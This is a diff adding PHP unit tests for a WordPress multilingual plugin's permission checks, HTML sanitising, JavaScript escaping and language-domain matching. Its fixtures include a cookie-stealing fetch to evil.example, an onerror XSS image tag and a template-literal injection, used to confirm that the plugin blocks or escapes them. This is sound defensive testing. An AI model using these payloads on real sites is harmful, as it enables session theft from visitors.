@@ -9,17 +9,40 @@
  */
 // Tests der Teile, die ohne WordPress laufen: php tests/units.php
 // (Rueckgabewert 1, wenn eine Pruefung fehlschlaegt)
+if (PHP_SAPI !== "cli") {
+    exit(1);
+}
 
 define("ABSPATH", __DIR__ . "/");
 define("DJS_ML_PLUGIN", "djs-wallstreet-pro-multilingual");
 // Nur, was die Dateien beim Laden und in den geprueften Funktionen brauchen
 function add_filter(...$args): bool { return true; }
 function add_action(...$args): bool { return true; }
-function wp_kses_post($text) { return $text; }
+function do_action(...$args): void {}
+// Der HTML-Filter von WordPress, auf das Noetige verkuerzt: Script-Elemente und Ereignis-Attribute fallen weg.
+function wp_kses_post($text) {
+    $text = (string) preg_replace('~<script\b[^>]*>.*?</script>~is', "", (string) $text);
+    return (string) preg_replace('~\s+on[a-z]+\s*=\s*(?:"[^"]*"|\'[^\']*\'|[^\s>]+)~i', "", $text);
+}
+// Wie in WordPress (formatting.php)
+function wp_pre_kses_less_than($content) {
+    return preg_replace_callback('%<[^>]*?((?=<)|>|$)%', static fn($m) => str_contains($m[0], ">") ? $m[0] : esc_html($m[0]), $content);
+}
+function sanitize_text_field($text): string { return trim(strip_tags((string) $text)); }
 function esc_html($text): string { return htmlspecialchars((string) $text, ENT_QUOTES, "UTF-8"); }
 function esc_attr($text): string { return htmlspecialchars((string) $text, ENT_QUOTES, "UTF-8"); }
+// Rechte des angemeldeten Nutzers: $GLOBALS["caps"]
+function current_user_can(string $cap, ...$args): bool { return in_array($cap, $GLOBALS["caps"] ?? [], true); }
+// Optionen im Speicher
+function get_option(string $name, $default = false) { return $GLOBALS["options"][$name] ?? $default; }
+function update_option(string $name, $value, $autoload = null): bool { $GLOBALS["options"][$name] = $value; return true; }
 
+require dirname(__DIR__) . "/includes/languages.php";
+require dirname(__DIR__) . "/includes/access.php";
 require dirname(__DIR__) . "/includes/translator.php";
+require dirname(__DIR__) . "/includes/translations.php";
+require dirname(__DIR__) . "/includes/options.php";
+require dirname(__DIR__) . "/includes/frame.php";
 require dirname(__DIR__) . "/includes/sliders.php";
 
 $count = 0;
@@ -118,6 +141,78 @@ check("ohne Treffer: nur, was in keinem Script steht", DJS_ML_Translator::unused
 ]), ['quo+=","', '/^krank/']);
 check("ohne Treffer: keine Ersetzungen", DJS_ML_Translator::unused_code($page, []), []);
 check("ohne Treffer: Seite ohne Script", DJS_ML_Translator::unused_code("<p>Text</p>", ["a" => "b"]), ["a"]);
+
+// ---------- Rechte: Sonderersetzungen nur mit unfiltered_html ----------
+
+$have = ["/^(Steigung|Neigung)/" => "/^(Rise|Slope)/"];
+$evil = ["/^(Steigung|Neigung)/" => "/^(Rise|Slope)/", "berechne();" => "berechne();fetch('//evil.example/'+document.cookie);"];
+check("code: ohne Recht bleibt der alte Stand", djs_ml_code_for_user($evil, $have, false), [$have, true]);
+check("code: ohne Recht auch kein Herausnehmen", djs_ml_code_for_user([], $have, false), [$have, true]);
+check("code: ohne Recht unveraendert zurueck ist kein Versuch", djs_ml_code_for_user($have + ["x" => ""], $have, false), [$have + ["x" => ""], false]);
+check("code: mit Recht wie gewuenscht", djs_ml_code_for_user($evil, $have, true), [$evil, false]);
+check("Kommandozeile gilt nur mit DJS_ML_CLI", djs_ml_is_cli(), false);
+$GLOBALS["caps"] = ["unfiltered_html"];
+check("unfiltered_html heisst vertrauenswuerdig", djs_ml_user_trusted(), true);
+$GLOBALS["caps"] = ["manage_options", "edit_theme_options"];
+check("Site-Admin ohne unfiltered_html nicht", djs_ml_user_trusted(), false);
+
+// ---------- Rechte: Uebersetzungen ohne unfiltered_html ----------
+
+$xss = '<img src=x onerror=alert(document.domain)>Ergebnis';
+check("Script-Zeichenkette: Ereignis-Attribut faellt weg", djs_ml_untrusted_string($xss, ["js"]), "<img src=x>Ergebnis");
+check("Kurzcode-Angabe: ebenso", djs_ml_untrusted_string($xss, ["html", "shortcode"]), "<img src=x>Ergebnis");
+check("Feld: ebenso", djs_ml_untrusted_string($xss, ["meta"]), "<img src=x>Ergebnis");
+check("unbekannte Stelle: ebenso", djs_ml_untrusted_string($xss, []), "<img src=x>Ergebnis");
+check("Text und Attribut maskiert der Uebersetzer selbst", djs_ml_untrusted_string($xss, ["html", "attr"]), $xss);
+check("ohne < bleibt der Text", djs_ml_untrusted_string("3 > 2 & mehr", ["js"]), "3 > 2 & mehr");
+check("< ohne Auszeichnung wird kein Element", djs_ml_untrusted_string("a < b", ["js"]), "a &lt; b");
+check("Marken eines Satzes bleiben", djs_ml_untrusted_string("<1>Link</1> danach", ["meta"]), "<1>Link</1> danach");
+$candidates = ["Ergebnis" => ["where" => ["js"]], "Hinweis" => ["where" => ["js"]]];
+check("nur geaenderte Eintraege werden gefiltert", djs_ml_untrusted_strings(
+    ["Ergebnis" => '<b onclick="x()">Result</b>', "Hinweis" => '<i onclick="y()">Note</i>'],
+    ["Ergebnis" => '<b onclick="x()">Result</b>'], $candidates
+), ["Ergebnis" => '<b onclick="x()">Result</b>', "Hinweis" => "<i>Note</i>"]);
+
+// ---------- Uebersetzer: Zeichenketten im Script ----------
+
+check("js_escape: Backtick und \${", DJS_ML_Translator::js_escape("a`b\${c}", "`"), "a\\`b\\\${c}");
+check("js_escape: Script-Ende und Kommentaranfang", DJS_ML_Translator::js_escape("</script><!--", '"'), "<\\/script>\\x3C!--");
+check("Vorlage: Uebersetzung beginnt keinen Ausdruck", DJS_ML_Translator::translate("<script>var s=`Jahre`;var t='Jahre';</script>", ["Jahre" => "years \${alert(1)}`+x+`"]),
+    "<script>var s=`years \\\${alert(1)}\\`+x+\\``;var t='years \\\${alert(1)}\\`+x+\\`';</script>");
+
+// ---------- Rechte: Texte aus Einstellungen ----------
+
+$GLOBALS["options"][DJS_ML_CUSTOMIZER_FIELDS] = ["wallstreet_pro_options" => ["google_analytics" => ["Global: Analytics", "textarea"], "footer_text" => ["Footer", "text", "edit_theme_options"]]];
+check("Felder von vor 0.9.13 verlangen unfiltered_html", djs_ml_customizer_fields()["wallstreet_pro_options"]["google_analytics"][2], "unfiltered_html");
+check("Feld mit eigener Berechtigung behaelt sie", djs_ml_customizer_fields()["wallstreet_pro_options"]["footer_text"][2], "edit_theme_options");
+$GLOBALS["caps"] = ["manage_options", "edit_theme_options"];
+check("Site-Admin: Analytics-Feld nicht", djs_ml_may_edit_field(["Analytics", "textarea", "unfiltered_html"]), false);
+check("Site-Admin: Textfeld ja", djs_ml_may_edit_field(["Footer", "text", "edit_theme_options"]), true);
+check("ohne Angabe gilt manage_options", djs_ml_may_edit_field(["Toolbox", "text"]), true);
+$GLOBALS["options"]["wallstreet_pro_options"] = ["google_analytics" => "gtag('config', 'G-1'); // Statistik", "footer_text" => "Alle Rechte vorbehalten"];
+djs_ml_register_option_texts("wallstreet_pro_options", "Theme", static fn() => [
+    "google_analytics" => ["Analytics", "textarea", "unfiltered_html"],
+    "footer_text" => ["Footer", "text", "edit_theme_options"],
+]);
+$GLOBALS["options"]["djs_ml_texts_en"] = ["wallstreet_pro_options" => ["google_analytics" => "gtag('config', 'G-1');"]];
+djs_ml_save_option_translations("en", ["wallstreet_pro_options" => ["google_analytics" => "fetch('//evil.example/'+document.cookie)", "footer_text" => "All rights reserved"]]);
+check("Speichern: Feld ohne Recht bleibt, das andere wird uebernommen", $GLOBALS["options"]["djs_ml_texts_en"],
+    ["wallstreet_pro_options" => ["google_analytics" => "gtag('config', 'G-1');", "footer_text" => "All rights reserved"]]);
+check("Seite: nur Felder mit Recht", array_keys(djs_ml_option_group_fields(djs_ml_option_texts()[0])), ["footer_text"]);
+$GLOBALS["caps"] = ["manage_options", "edit_theme_options", "unfiltered_html"];
+check("Super-Admin: alle Felder", array_keys(djs_ml_option_group_fields(djs_ml_option_texts()[0])), ["google_analytics", "footer_text"]);
+$GLOBALS["caps"] = [];
+
+// ---------- Sprach-Domain: Port und Schreibung ----------
+
+check("Domain gleich", djs_ml_host_matches("en.example.de", "en.example.de"), true);
+check("Standard-Port zaehlt nicht", djs_ml_host_matches("en.example.de:443", "en.example.de"), true);
+check("Port 80 ebenso", djs_ml_host_matches("EN.Example.de:80", "en.example.de"), true);
+check("anderer Port ist eine andere Adresse", djs_ml_host_matches("en.example.de:8080", "en.example.de"), false);
+check("Website mit eigenem Port", djs_ml_host_matches("en.example.de:8080", "en.example.de", 8080), true);
+check("eigener Port fehlt", djs_ml_host_matches("en.example.de", "en.example.de", 8080), false);
+check("andere Sprache", djs_ml_host_matches("de.example.de", "en.example.de"), false);
+check("leere Domain", djs_ml_host_matches("", ""), false);
 
 echo "$count Pruefungen, $fails Fehler\n";
 exit($fails ? 1 : 0);
